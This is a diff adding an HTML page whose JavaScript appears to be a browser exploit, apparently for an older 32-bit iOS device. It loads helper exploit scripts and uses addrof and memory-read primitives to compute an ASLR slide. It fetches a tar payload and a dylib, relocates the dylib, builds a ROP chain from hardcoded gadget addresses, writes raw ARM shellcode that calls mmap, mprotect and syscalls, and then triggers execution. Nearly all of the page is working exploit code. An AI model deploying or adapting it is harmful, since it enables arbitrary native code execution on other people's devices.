@@ -1,0 +1,159 @@
+<!doctype html><html><head><meta charset="utf-8"></head><body style="background:#000;color:#eee;font:16px -apple-system,Helvetica"><meta name="viewport" content="width=device-width"><h3 id="s" style="margin:12px;font-weight:400;word-break:break-all">loading</h3>
+<script>
+function mark(m){ try{ var e=document.getElementById('s'); if(e) e.textContent=m; }catch(_){} try{ (new Image()).src='/log?d='+encodeURIComponent(m)+'&t='+Date.now(); }catch(_){} }
+function retry(why){
+  var m=/[?&]a=(\d+)/.exec(location.search), n=m?+m[1]:0;
+  if(n>=20){ mark('GIVEUP '+why); return; }
+  mark('RETRY '+why+' '+(n+1));
+  setTimeout(function(){ location.replace('run_s1.html?a='+(n+1)+'&x='+Date.now()); }, 400);
+}
+window.onerror=function(m,u,l){ mark('ONERROR '+m+' @'+l); return true; };
+</script>
+<script>var CVE7117_NOAUTO=1;</script>
+<script src="cve7117.js?v=9"></script>
+<script src="v0map9.js"></script>
+<script>
+(function(){
+  function fn(addr,go){ var x=addr; if(go) new x(x=function(){}); }
+  function g(x){ return x*3+1; }
+
+    // --- async fetch with a repaint between stages, so the status line
+    //     always shows the last thing that happened ---
+    var names=['__procyon.tar'];
+    var dylibName='v0rtex9.dylib';
+    function getBin(url, cb, eb){
+      var x=new XMLHttpRequest(); x.open('GET',url,true); x.responseType='arraybuffer';
+      x.onload=function(){ if(x.status!==200){ eb('st '+x.status); return; } cb(new Uint8Array(x.response)); };
+      x.onerror=function(){ eb('net'); };
+      x.send();
+    }
+    mark('FETCH');
+    setTimeout(function(){
+      getBin(names[0], function(tar){
+        mark('TAR '+tar.length);
+        setTimeout(function(){
+          getBin(dylibName, function(dyl){
+            var nm=names[0], nl=nm.length, total=4+nl+4+tar.length;
+            var payload=new Uint8Array(total), po=0;
+            payload[po++]=nl&255;payload[po++]=(nl>>8)&255;payload[po++]=(nl>>16)&255;payload[po++]=(nl>>24)&255;
+            for(var ci=0;ci<nl;ci++)payload[po++]=nm.charCodeAt(ci)&255;
+            var dl=tar.length;
+            payload[po++]=dl&255;payload[po++]=(dl>>8)&255;payload[po++]=(dl>>16)&255;payload[po++]=(dl>>24)&255;
+            for(var di=0;di<dl;di++)payload[po++]=tar[di];
+            tar=null; nm=null;
+            window.__tessera_payload=payload;
+            window.__tessera_dylib=dyl;
+            dyl=(function(x){var n=V0MAP.size+0x2000;if(x.length>=n)return x;var y=new Uint8Array(n);y.set(x);return y;})(dyl);
+            mark('PAYLOAD '+payload.length+' dyl='+dyl.length);
+            setTimeout(function(){ RUN(payload, dyl); }, 80);
+          }, function(e){ mark('ERR dylib '+e); });
+        }, 40);
+      }, function(e){ mark('ERR tar '+e); });
+    }, 80);
+
+    function RUN(payload, dylibBuf){
+  try {
+    mark('START');
+    var ws=0; for (var i=0;i<20000;i++) ws += g(i);
+    mark('GW');
+    var probe=new Uint32Array(1024);
+    mark('A0');
+    var s=null, t1=0;
+    for (; t1 < 12 && !s; t1++) s=G.addrofSetup([probe,g],[0x5151,0x5252]);
+    mark('A1 '+(s?'ok':'fail')+' t='+t1);
+    if(!s){ retry('noland'); return; }
+    var s2=null, t2=0;
+    for (; t2 < 12 && !s2; t2++) s2=G.addrofSetup([payload,dylibBuf],[0x6161,0x6262]);
+    mark('A1b '+(s2?'ok':'fail')+' t='+t2);
+    if(!s2){ retry('noland2'); return; }
+    s.probe=probe; G.readSetup();
+    var phdr0=G.readBytes(s2.obj0,32);
+    var dhdr0=G.readBytes(s2.obj1,32);
+    var hdr=G.readBytes(s.obj0,32);
+    mark('A2 '+(hdr?'hdr':'nohdr'));
+    if(!hdr){ retry('noread'); return; }
+    var w=function(i){return (hdr[i]|(hdr[i+1]<<8)|(hdr[i+2]<<16)|(hdr[i+3]<<24))>>>0;};
+    var p=w(16);
+    var ww=function(h,i){return (h[i]|(h[i+1]<<8)|(h[i+2]<<16)|(h[i+3]<<24))>>>0;};
+    var payloadData=phdr0?ww(phdr0,16):0;
+    var dylibData=dhdr0?ww(dhdr0,16):0;
+    mark('ADDRS p='+G.H(payloadData)+' d='+G.H(dylibData)+' dl='+dylibBuf.length);
+    if(!payloadData||!dylibData){ retry('noaddr'); return; }
+    var structPtr=G.rd32(s.obj0), ci=G.rd32((structPtr+44)>>>0), destroy=G.rd32((ci+12)>>>0);
+    var slide=(destroy-0x1e80d00f)>>>0;
+    mark('A3 p='+G.H(p)+' slide='+G.H(slide));
+
+    // ---- relocate the image: binds now, rebases in the loader ----
+    var u32w = function(o, v) { dylibBuf[o] = v & 255; dylibBuf[o+1] = (v>>8) & 255;
+                               dylibBuf[o+2] = (v>>16) & 255; dylibBuf[o+3] = (v>>24) & 255; };
+    for (var bi = 0; bi < V0MAP.binds.length; bi++) {
+      var bb = V0MAP.binds[bi];
+      u32w(bb[0], (bb[1] + slide) >>> 0);
+    }
+    for (var ri = 0; ri < V0MAP.rebases.length; ri++) {
+      u32w(V0MAP.tab + ri * 4, V0MAP.rebases[ri]);
+    }
+    mark('RELOC binds=' + V0MAP.binds.length + ' rebases=' + V0MAP.rebases.length);
+    var longjmp=(0x1a6902c8+slide)>>>0;
+    var popg=((0x1a153848+slide)|1)>>>0;
+    var jwf=G.rd32((0x3864d550+slide)>>>0);
+    var poolStart=G.rd32((0x3864d548+slide)>>>0);
+    var gAddr=s.obj1;
+    var gExec=G.rd32(gAddr+20);
+    var gJc=G.rd32((gExec+20)>>>0);
+    var gCode=G.rd32((gJc+12)>>>0);
+    var gOff=((gCode & ~1) - poolStart)>>>0;
+    mark('A4 jwf='+G.H(jwf)+' pool='+G.H(poolStart)+' code='+G.H(gCode)+' off='+G.H(gOff));
+    if (poolStart < 0x100000 || poolStart >= 0x7f000000) {
+      mark('POOLBAD '+G.H(poolStart)+' - close this tab and open the page again');
+      return;
+    }
+    mark('POOL '+G.H(poolStart));
+    for (var i=0;i<1024;i++) probe[i]=0;
+    var fstruct=(p+0x400)>>>0, fclass=(p+0x500)>>>0, rop=(p+0x600)>>>0, sc=(p+0x800)>>>0;
+    probe[0]=fstruct; probe[1]=0x00080000; probe[7]=rop; probe[8]=popg;
+    probe[(0x400/4)+11]=fclass;
+    probe[(0x500/4)+11]=longjmp;
+    var scw=[3852428112, 3814064128, 167772178, 3801046997, 3852444520, 3834986500, 3766906884, 3852407552, 3766554631, 3818922242, 3780182018, 704643078, 3785359367, 3852407528, 3818921991, 3852419792, 3778019124, 3813670912, 2852126723, 3797590017, 452984815, 3942645759, 3925868704, 3852436156, 3852440252, 3785400327, 3839406081, 3838488577, 3797520385, 452984827, 3852436164, 3852440244, 3835207684, 3885477898, 3767250951, 3884429322, 3797520385, 452984825, 3852419700, 3785359367, 3852407460, 3818921989, 3778019124, 3785392128, 3852419676, 3852403344, 3766484999, 3852407436, 3818921987, 3778019124, 3767042048, 3818913795, 3801026560, 3925868545, 544744788, 30757, 3785367559, 3785371656, 3852419628, 3778019124, 3852419616, 3818913794, 3785363463, 3852411424, 3778019124, 3818913792, 3852407344, 3818921987, 3852415504, 3823128576, 3818938368, 3818954752, 3818962944, 3912045664, 3852419552, 3778019124, 3800944656, 3785392128, 3814195200, 2852126800, 3818913795, 3801026560, 3925868545, 544744787, 30757, 3852411364, 3785371656, 3852419512, 3778019124, 3818913792, 3852407276, 3818921987, 3852415408, 3823128576, 3818938368, 3818954752, 3818962944, 3912045664, 3852419456, 3778019124, 3800944656, 3785392128, 3814195200, 2852126778, 3818913795, 3801026560, 3925868545, 544744787, 30757, 3852411296, 3785371656, 3852419416, 3778019124, 3818913792, 3852407184, 3818921987, 3852415312, 3823128576, 3818938368, 3818954752, 3818962944, 3912045664, 3852419360, 3778019124, 3800944656, 3785392128, 3814195200, 2852126756, 3818913795, 3801026560, 3925868545, 544744787, 30757, 3852411204, 3785371656, 3852419320, 3778019124, 3852403000, 3852419352, 3778019124, 3785392128, 3814195200, 167772170, 3818913795, 3801026560, 3925868545, 544744781, 30757, 3785367560, 3852415240, 3852419260, 3778019124, 3852439804, 3925868555, 3818913795, 3801026560, 3925868544, 88, 3852419228, 3778019124, 3925868565, 3852439732, 3925868546, 3852439752, 3925868544, 3852439748, 3785412616, 3767390217, 3818958848, 3818913795, 3801026560, 3925868545, 544744788, 30757, 3785367559, 3785371656, 3852419156, 3778019124, 3852419164, 3766763527, 3852402776, 3852406872, 3778019124, 3942645758, 3852419156, 3778019124, 3851431936, 3818913795, 3801026560, 3925868545, 544744774, 30757, 3785367559, 3852419088, 3778019124, 3942645746, 286331137, 286331138, 286331139, 286331140, 286331141, 286331142, 286331143, 286331144, 286331145, 286331146, 286331147, 286331148, 1048576, 286331150, 286331151, 286331152, 286331153, 286331154, 286331155, 262144, 65536, 131072, 16515072, 8388608, 4194304, 2097152, 1048576, 524288, 6];
+    scw[196]=(V0MAP.extra.mmap+slide)>>>0;
+    scw[197]=(V0MAP.extra.mprotect+slide)>>>0;
+    scw[198]=(V0MAP.extra.sysc+slide)>>>0;
+    scw[199]=(V0MAP.extra.syslog+slide)>>>0;
+    scw[200]=dylibData>>>0;
+    scw[201]=V0MAP.size;
+    scw[202]=0x1002;
+    scw[203]=V0MAP.run;
+    scw[204]=payloadData>>>0;
+    scw[205]=payload.length;
+    scw[206]=V0MAP.rebases.length;
+    scw[207]=(V0MAP.extra.error+slide)>>>0;
+    scw[209]=(dylibData + V0MAP.tab)>>>0;
+    scw[210]=(V0MAP.extra.malloc+slide)>>>0;
+    scw[211]=V0MAP.textend;
+    scw[212]=V0MAP.datasize;
+    scw[213]=0x1802;
+    scw[214]=poolStart>>>0;
+    for (var i=0;i<scw.length;i++) probe[(0x800/4)+i]=scw[i];
+    var G1=((0x1a0e003e+slide)|1)>>>0;
+    var G2=((0x1b0e1bf8+slide)|1)>>>0;
+    var GT=((0x1a06edf8+slide)|1)>>>0;
+    var sysc=((0x1a68d481+slide)|1)>>>0;
+    var C=0x600/4, k=0;
+    probe[C+k]=gOff; probe[C+k+1]=0; probe[C+k+2]=sc; probe[C+k+3]=900; probe[C+k+4]=G1;
+    probe[C+k+5]=jwf; probe[C+k+6]=G2; probe[C+k+7]=0; probe[C+k+8]=0; probe[C+k+9]=popg; k+=10;
+    probe[C+k]=2; probe[C+k+1]=(gCode & ~1)>>>0; probe[C+k+2]=900; probe[C+k+3]=sysc;
+    probe[C+k+4]=GT; probe[C+k+5]=0; probe[C+k+6]=popg; k+=7;
+    probe[C+k]=0; probe[C+k+1]=0; probe[C+k+2]=0; probe[C+k+3]=0; probe[C+k+4]=(gCode & ~1)>>>0;
+    mark('SCW '+G.H(probe[0x800/4])+','+G.H(probe[0x800/4+11]));
+    var cs=[]; for (var ci=0;ci<35;ci++) cs.push(G.H(probe[C+ci]));
+    mark('CHAIN '+cs.join(','));
+    mark('BUILT');
+    for (var i=0;i<20000;i++) fn(p,false);
+    mark('HOT');
+    fn(p,true);
+    mark('SURVIVED');
+  } catch(e){ mark('EX '+(''+e).slice(0,80)); }
+  }
+})();
+</script>
+</body></html>
